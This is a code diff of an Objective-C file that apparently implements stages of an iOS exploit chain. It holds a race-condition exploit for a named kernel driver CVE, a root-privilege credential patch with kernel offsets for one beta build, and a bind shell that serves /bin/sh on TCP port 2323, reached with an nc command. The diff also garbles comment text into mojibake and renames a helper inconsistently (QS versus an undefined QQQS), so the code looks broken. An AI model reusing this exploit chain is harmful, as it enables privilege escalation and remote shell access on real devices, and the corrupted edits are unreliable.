@@ -1,22 +1,22 @@
-// ---------------------------------------------------------------------------
-// QS27.m — "Тихий шёлк" stage-3/4/5 modules for iPhone 15 Plus / iOS 27.0 beta 3
-// (24A5380h). Derived from the 27.0↔27.2 fix-diff hunt (ios27/) and the
+﻿// ---------------------------------------------------------------------------
+// QS27.m вЂ” "РўРёС…РёР№ С€С‘Р»Рє" stage-3/4/5 modules for iPhone 15 Plus / iOS 27.0 beta 3
+// (24A5380h). Derived from the 27.0в†”27.2 fix-diff hunt (ios27/) and the
 // on-device crash receipt (CVE-2026-112611 fired in QuickLookUIExtension at
-// 0x3ff000000000001c — see ios27/WINS.md V1).
+// 0x3ff000000000001c вЂ” see ios27/WINS.md V1).
 //
-//  ModAveRace    — CVE-2026-84607: AVEVideoEncoder eEncType-vs-session race.
+//  ModAveRace    вЂ” CVE-2026-84607: AVEVideoEncoder eEncType-vs-session race.
 //                  The fix (client eEncType@+0x58 vs session sEnc.eType@+0x270,
 //                  string "EncType mismatch with session") landed in the
-//                  beta2→beta4 step of the 27.0 cycle — ABSENT on 24A5380h,
-//                  so the race is LIVE on this build. Sandboxed app →
+//                  beta2в†’beta4 step of the 27.0 cycle вЂ” ABSENT on 24A5380h,
+//                  so the race is LIVE on this build. Sandboxed app в†’
 //                  kernel privileges (advisory 149034 wording).
-//  ModRootPatch  — the uid-0 recipe with offsets derived from THIS build's
+//  ModRootPatch  вЂ” the uid-0 recipe with offsets derived from THIS build's
 //                  kernelcache (OFFSETS-24A5380h.md):
 //                  current_proc = *(u64*)(tpidr_el1+0x410) [fn 0xfffffff00a42fd0c],
 //                  p_ucred=proc+0x08, cr_uid=cred+0x18, cr_ruid=+0x1c,
 //                  cr_gid=+0x28, cr_rgid=+0x68.
-//  ModShellD     — the system terminal: TCP:2323, /bin/sh per connection.
-//                  Run AFTER a kernel R/W + ucred patch → root shell; without
+//  ModShellD     вЂ” the system terminal: TCP:2323, /bin/sh per connection.
+//                  Run AFTER a kernel R/W + ucred patch в†’ root shell; without
 //                  it, it is a shell as the app's own uid (still a real iOS
 //                  terminal on a stock phone, no jailbreak needed).
 // ---------------------------------------------------------------------------
@@ -39,7 +39,7 @@
 #import "Modules.h"
 #import "Util.h"
 
-static NSString *S(const char *fmt, ...) {
+static NSString *QS(const char *fmt, ...) {
     va_list ap; va_start(ap, fmt);
     char buf[4096]; vsnprintf(buf, sizeof(buf), fmt, ap);
     va_end(ap);
@@ -84,14 +84,14 @@ static void *ave_flip(void *p) {
 
 NSString *ModAveRace(void) {
     NSMutableString *out = [NSMutableString string];
-    [out appendString:@"AVE2 race (CVE-2026-84607) — LIVE on 24A5380h\n"];
+    [out appendString:@"AVE2 race (CVE-2026-84607) вЂ” LIVE on 24A5380h\n"];
     [out appendString:@"fix guard 'EncType mismatch with session' absent on this build\n"];
     io_connect_t c = ave_open();
     if (c == IO_OBJECT_NULL) {
         [out appendString:@"AppleAVEVideoEncoder userclient: OPEN FAILED\n"];
         return out;
     }
-    [out appendString:S("userclient=%#x\n", c)];
+    [out appendString:QS("userclient=%#x\n", c)];
     ave_sweep();
     [out appendString:@"selector sweep 0..64 done\n"];
     /* the race: flip the client encoder type while frames are in flight */
@@ -107,7 +107,7 @@ NSString *ModAveRace(void) {
 }
 
 // ---------------------------------------------------------------------------
-// root patch (stage 4) — offsets for 24A5380h
+// root patch (stage 4) вЂ” offsets for 24A5380h
 // ---------------------------------------------------------------------------
 NSString *ModRootPatch(void) {
     NSMutableString *out = [NSMutableString string];
@@ -116,13 +116,13 @@ NSString *ModRootPatch(void) {
     [out appendString:@"  p_ucred = proc+0x08\n"];
     [out appendString:@"  cr_uid=cred+0x18  cr_ruid=+0x1c  cr_gid=+0x28  cr_rgid=+0x68\n"];
     [out appendString:@"  p_csblob = proc+0x18\n"];
-    [out appendString:S("this process: uid=%d euid=%d\n", getuid(), geteuid())];
-    [out appendString:@"needs kernel R/W (AVE race / IOSurface UAF) to apply — see QS27 root_patch_24A5380h.c\n"];
+    [out appendString:QS("this process: uid=%d euid=%d\n", getuid(), geteuid())];
+    [out appendString:@"needs kernel R/W (AVE race / IOSurface UAF) to apply вЂ” see QS27 root_patch_24A5380h.c\n"];
     return out;
 }
 
 // ---------------------------------------------------------------------------
-// system terminal (stage 5) — TCP:2323, /bin/sh per connection
+// system terminal (stage 5) вЂ” TCP:2323, /bin/sh per connection
 // ---------------------------------------------------------------------------
 static int g_shelld_fd = -1;
 
@@ -176,7 +176,7 @@ NSString *ModShellD(void) {
     signal(SIGCHLD, SIG_IGN);
     signal(SIGPIPE, SIG_IGN);
     int s = socket(AF_INET, SOCK_STREAM, 0);
-    if (s < 0) return S("socket: %s", strerror(errno));
+    if (s < 0) return QQQS("socket: %s", strerror(errno));
     int one = 1;
     setsockopt(s, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one));
     struct sockaddr_in a;
@@ -186,9 +186,9 @@ NSString *ModShellD(void) {
     a.sin_addr.s_addr = htonl(INADDR_ANY);
     if (bind(s, (struct sockaddr *)&a, sizeof(a)) != 0) {
         close(s);
-        return S("bind :2323: %s", strerror(errno));
+        return QQQS("bind :2323: %s", strerror(errno));
     }
-    if (listen(s, 8) != 0) { close(s); return S("listen: %s", strerror(errno)); }
+    if (listen(s, 8) != 0) { close(s); return QQQS("listen: %s", strerror(errno)); }
     g_shelld_fd = s;
     dispatch_async(dispatch_get_global_queue(0, 0), ^{
         for (;;) {
@@ -199,5 +199,5 @@ NSString *ModShellD(void) {
             pthread_detach(t);
         }
     });
-    return S("shelld listening on :2323 — from PC: python -m pymobiledevice3 usbmux forward 2323 2323 && nc 127.0.0.1 2323");
+    return QQQS("shelld listening on :2323 вЂ” from PC: python -m pymobiledevice3 usbmux forward 2323 2323 && nc 127.0.0.1 2323");
 }
